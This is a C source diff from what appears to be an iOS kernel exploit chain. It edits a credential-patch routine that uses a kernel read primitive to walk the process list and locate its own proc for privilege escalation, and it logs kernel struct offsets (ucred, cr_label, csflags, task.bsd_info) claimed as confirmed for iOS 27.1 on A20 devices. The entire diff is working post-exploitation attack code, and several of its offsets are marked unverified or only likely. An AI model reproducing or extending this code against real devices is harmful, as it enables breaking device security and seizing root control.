@@ -32507,8 +32507,18 @@ static void r520_credential_patch(void) {
     /* Real path — only reached when kernel R/W is plugged in */
     rlog("kernel_task: 0x%llx\n", kernel_task);
 
-    uint64_t kernel_proc = kread64_fn(kernel_task + POST_TASK_BSD_INFO);
-    rlog("kernel proc (bsd_info): 0x%llx\n", kernel_proc);
+    /* Try primary offset (0x410 from asuka4scape), fall back to 0x418 */
+    uint64_t bsd_info_offset = POST_TASK_BSD_INFO;
+    uint64_t kernel_proc = kread64_fn(kernel_task + bsd_info_offset);
+    rlog("kernel proc (bsd_info@0x%llx): 0x%llx\n", bsd_info_offset, kernel_proc);
+
+    /* Validate: kernel_proc should be a kernel heap pointer (0xFFFFFFF...) */
+    if (!kernel_proc || (kernel_proc >> 40) != 0xFFFFFF) {
+        rlog("WARN: bsd_info@0x410 looks invalid, trying 0x418...\n");
+        bsd_info_offset = 0x418;
+        kernel_proc = kread64_fn(kernel_task + bsd_info_offset);
+        rlog("kernel proc (bsd_info@0x418): 0x%llx\n", kernel_proc);
+    }
 
     /* Walk proc list to find our process */
     rlog("\n--- Step 2: Find our proc by PID ---\n");
@@ -32533,7 +32543,7 @@ static void r520_credential_patch(void) {
         uint64_t task = smr_decode(task_raw);
         if (!task) break;
 
-        uint64_t next_bsd = kread64_fn(task + POST_TASK_BSD_INFO);
+        uint64_t next_bsd = kread64_fn(task + bsd_info_offset);
         if (next_bsd == cur_proc || !next_bsd) break;
         cur_proc = next_bsd;
         proc_count++;
@@ -36360,12 +36370,20 @@ static void r540_offset_extractor(void) {
     rlog("  Total: %d regions (RW=%d, X=%d), %llu MB virtual\n",
          rcount, rw_count, rx_count, (unsigned long long)(total_virt / (1024*1024)));
 
-    rlog("\n=== Offset Verification Needed (after kernel R/W) ===\n");
-    rlog("  task.bsd_info = 0x410 (asuka4scape, unverified A20)\n");
-    rlog("  proc.csflags = 0x2B8 (asuka4scape, unverified A20)\n");
-    rlog("  thread.t_tro = 0x3F0 (CONFIRMED from kernelcache context switch routine)\n");
-    rlog("  SMR base = 2 for 27.x (unverified)\n");
-    rlog("  T1SZ = 0x11 for A20 Pro (from offsets.yaml A16+)\n");
+    rlog("\n=== Offset Status (from iOS 27.1 kernelcache analysis) ===\n");
+    rlog("  proc.p_pid        = 0x60  CONFIRMED (accessor pattern)\n");
+    rlog("  proc.p_proc_ro    = 0x18  CONFIRMED (accessor pattern)\n");
+    rlog("  proc_ro.pr_task   = 0x08  CONFIRMED (accessor pattern)\n");
+    rlog("  proc_ro.p_ucred   = 0x28  CONFIRMED (accessor pattern)\n");
+    rlog("  ucred.cr_label    = 0x78  CONFIRMED (accessor pattern)\n");
+    rlog("  thread.t_tro      = 0x3F0 CONFIRMED (context switch routine)\n");
+    rlog("  thread.threads_next= 0x3E0 CONFIRMED (context switch routine)\n");
+    rlog("  task.bsd_info     = 0x410 LIKELY (asuka4scape); 0x418 POSSIBLE\n");
+    rlog("    NOTE: 0x410 has 3.2:1 LDR:STR ratio, 0x418 has 7.7:1\n");
+    rlog("    Both are task struct fields. Try 0x410 first, fall back to 0x418.\n");
+    rlog("  proc.csflags      = 0x2B8 LIKELY (asuka4scape); 0x2C0 POSSIBLE\n");
+    rlog("  SMR base          = 2 (from offsets.yaml, unverified 27.x)\n");
+    rlog("  T1SZ              = 0x11 (from offsets.yaml A16+)\n");
 
     rlog("\n=== Round 540 complete ===\n");
 }
